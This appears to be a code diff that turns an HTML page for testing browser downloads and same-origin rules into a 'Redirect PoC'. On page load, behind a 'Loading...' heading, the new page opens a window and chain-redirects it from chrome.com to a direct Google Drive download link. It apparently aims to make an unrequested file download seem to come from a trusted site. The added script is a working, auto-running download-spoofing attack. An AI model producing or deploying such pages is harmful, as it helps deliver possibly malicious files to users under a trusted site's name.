@@ -1,125 +1,35 @@
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Browser Download & SOP Test</title>
+  <meta charset="UTF-8">
+  <title>Redirect PoC</title>
+  <script>
+    function chainRedirect(w, urls, index = 0) {
+      if (index < urls.length) {
+        console.log("Redirecting to:", urls[index]);
+        w.location.replace(urls[index]);
 
-    <style>
-        body {
-            background: #1a1a1a;
-            color: #fff;
-            font-family: sans-serif;
-            text-align: center;
-            padding-top: 80px;
-        }
+        setTimeout(() => {
+          chainRedirect(w, urls, index + 1);
+        }, 400);
+      }
+    }
 
-        .box {
-            border: 1px solid #ff7113;
-            padding: 32px;
-            display: inline-block;
-            border-radius: 10px;
-            max-width: 480px;
-            width: 90%;
-        }
+    function startRedirect() {
+      let w = window.open("");
 
-        button {
-            padding: 12px 20px;
-            background: #ff7113;
-            color: #fff;
-            border: none;
-            cursor: pointer;
-            font-weight: bold;
-            border-radius: 6px;
-            margin: 6px;
-        }
-
-        .status {
-            margin-top: 16px;
-            font-size: 13px;
-            color: #ccc;
-            text-align: left;
-            background: #111;
-            padding: 12px;
-            border-radius: 6px;
-            overflow-wrap: anywhere;
-            white-space: pre-wrap;
-        }
-    </style>
+      setTimeout(() => {
+        chainRedirect(w, [
+          "https://chrome.com",
+          "https://drive.usercontent.google.com/download?id=1Ky6ckxHgrE6HUlAq9g842YXa2nyGO5pU&export=download&authuser=0&confirm=t&uuid=3f3bdd65-f5df-41f2-a3db-b3c19d4597d9&at=AGN2oQ3FkHMmkn5pRs1cbEG3gWGI:1773918923543"
+        ]);
+      }, 300);
+    }
+  </script>
 </head>
 
-<body>
-
-    <div class="box">
-        <h2>Browser Download & SOP Test</h2>
-
-        <p>
-            Origin saat ini: <strong id="originInfo"></strong>
-        </p>
-
-        <button type="button" id="downloadBtn">
-            1. Open Drive URL (_blank)
-        </button>
-
-        <button type="button" id="sopFetchBtn">
-            2. Test Cross-Origin Read (SOP/CORS)
-        </button>
-
-        <div class="status" id="statusLog" aria-live="polite">Ready.</div>
-    </div>
-
-    <script>
-        (function () {
-            const TEST_CONFIG = {
-                driveUrl: "https://drive.usercontent.google.com/download?id=1y2piqYUHSSrcHOCKaQy5EQbDb1IrX5Sh&export=download&authuser=0&confirm=t&uuid=5bdc824e-e9f2-4d16-b944-03088f37c506&at=AGN2oQ1FlDA48w-_QaRH1LvALFFA:1773898570212"
-            };
-
-            const originInfo = document.getElementById("originInfo");
-            const downloadBtn = document.getElementById("downloadBtn");
-            const sopFetchBtn = document.getElementById("sopFetchBtn");
-            const statusLog = document.getElementById("statusLog");
-
-            originInfo.textContent = window.location.origin || "null (file://)";
-
-            function logStatus(msg) {
-                statusLog.textContent = msg;
-            }
-
-            // 1. Aksi asli Anda: membuka URL Drive di tab baru dengan noopener,noreferrer
-            downloadBtn.addEventListener("click", function () {
-                logStatus("Opening Google Drive download in new tab...");
-                window.open(
-                    TEST_CONFIG.driveUrl,
-                    "_blank",
-                    "noopener,noreferrer"
-                );
-            });
-
-            // 2. Uji SOP/CORS: mencoba membaca respons lintas-origin lewat fetch()
-            sopFetchBtn.addEventListener("click", async function () {
-                logStatus("Testing cross-origin fetch() and response read...\nTarget: " + TEST_CONFIG.driveUrl);
-                try {
-                    const res = await fetch(TEST_CONFIG.driveUrl, {
-                        method: "GET",
-                        mode: "cors"
-                    });
-                    const bodyPreview = await res.text();
-                    logStatus(
-                        "[UNEXPECTED / CORS ALLOWED]\n" +
-                        "Status: " + res.status + "\n" +
-                        "Body length: " + bodyPreview.length + "\n" +
-                        "Preview: " + bodyPreview.slice(0, 200)
-                    );
-                } catch (err) {
-                    logStatus(
-                        "[SOP / CORS BLOCKED READ]\n" +
-                        "Error: " + err.name + " - " + err.message + "\n" +
-                        "Artinya JavaScript di origin ini tidak bisa membaca isi respons lintas-origin (SOP bekerja normal)."
-                    );
-                }
-            });
-        })();
-    </script>
-
+<body onload="startRedirect()">
+  <h3>Loading...</h3>
 </body>
 </html>
+
